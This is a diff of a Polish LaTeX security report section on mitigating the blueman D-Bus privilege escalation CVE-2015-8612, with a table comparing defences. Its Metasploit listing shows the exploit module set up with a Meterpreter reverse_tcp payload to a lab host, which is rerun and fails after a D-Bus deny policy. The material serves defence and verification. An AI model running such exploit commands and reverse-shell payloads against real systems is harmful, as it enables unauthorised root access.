+Po wdrożeniu polityki D-Bus i przeładowaniu konfiguracji ponownie uruchomiono ten sam moduł Metasploit z poziomu nieuprzywilejowanego konta \code{user} (\code{SESSION 1}). Jak przedstawiono w Listingu \ref{lst:cs2-mitigation-verify}, już na etapie automatycznego sprawdzenia moduł zgłosił brak dostępu do interfejsu \code{org.blueman.Mechanism.EnableNetwork}, a przy wymuszeniu uruchomienia (\code{ForceExploit true}) próba wykonania ładunku zakończyła się niepowodzeniem i nie utworzono sesji Meterpreter. Zestawienie wszystkich mechanizmów obronnych dla analizowanego wektora przedstawiono w Tabeli \ref{tab:cs2-mitygacje}.
 
 \noindent\begin{minipage}{\linewidth}
-\begin{lstlisting}[style=terminal, caption={Weryfikacja skuteczności mitygacji -- nieudana próba ponownej eksploatacji po wdrożeniu polityki D-Bus}, label={lst:cs2-mitigation-verify}]
+\begin{lstlisting}[style=terminal, basicstyle=\ttfamily\scriptsize\linespread{0.90}\selectfont, aboveskip=0.3em, belowskip=0.3em, caption={Weryfikacja skuteczności mitygacji: nieudana próba eksploatacji po wdrożeniu polityki D-Bus}, label={lst:cs2-mitigation-verify}]
 msf exploit(linux/local/blueman_set_dhcp_handler_dbus_priv_esc) > set SESSION 1
 SESSION => 1
 msf exploit(linux/local/blueman_set_dhcp_handler_dbus_priv_esc) > set PAYLOAD linux/x64/meterpreter/reverse_tcp
@@ -211,7 +190,7 @@ lhost => 192.168.100.1
 msf exploit(linux/local/blueman_set_dhcp_handler_dbus_priv_esc) > set ForceExploit true
 ForceExploit => true
 msf exploit(linux/local/blueman_set_dhcp_handler_dbus_priv_esc) > run
-[*] Started reverse TCP handler on 192.168.100.1:4444 
+[*] Started reverse TCP handler on 192.168.100.1:4444
 [!] SESSION may not be compatible with this module:
 [!]  * Unknown session arch
 [*] Running automatic check ("set AutoCheck false" to disable)
@@ -223,3 +202,18 @@ msf exploit(linux/local/blueman_set_dhcp_handler_dbus_priv_esc) > run
 \end{lstlisting}
 \end{minipage}
 
+\begin{table}[H]
+  \centering
+  \caption{Porównanie mechanizmów mitygujących podatność \texttt{CVE-2015-8612}}\label{tab:cs2-mitygacje}
+  \tablefont
+  \begin{tabularx}{\linewidth}{L{3.8cm} L{2.6cm} L{2.8cm} Y}
+    \toprule
+    \hcell{Mechanizm obronny} & \hcell{Warstwa} & \hcell{Status ochrony} & \hcell{Zakres i uwagi wdrożeniowe} \\
+    \midrule
+    Aktualizacja pakietu (\mbox{\code{blueman >= 2.0.3}}) & Aplikacja (\code{Network.py}) & \cmark\ Eliminuje błąd & Zastępuje \code{eval()} słownikiem klas i dodaje kontrolę Polkit \\
+    Wymuszenie autoryzacji Polkit (\code{org.blueman.network.setup}) & IPC / Autoryzacja & \cmark\ Blokuje bez hasła & Wymaga poświadczeń administratora przed obsługą żądania sieciowego \\
+    Polityka D-Bus \code{deny} (przetestowana) & Magistrala IPC (\code{dbus-daemon}) & \cmark\ Blokuje żądanie & Odrzuca komunikaty zwykłych kont przed wywołaniem demona \code{UID 0} \\
+    Odinstalowanie pakietu \code{blueman} & System operacyjny & \cmark\ Usuwa powierzchnię & Zalecane na serwerach i hostach bez obsługi interfejsu Bluetooth \\
+    \bottomrule
+  \end{tabularx}
+\end{table}
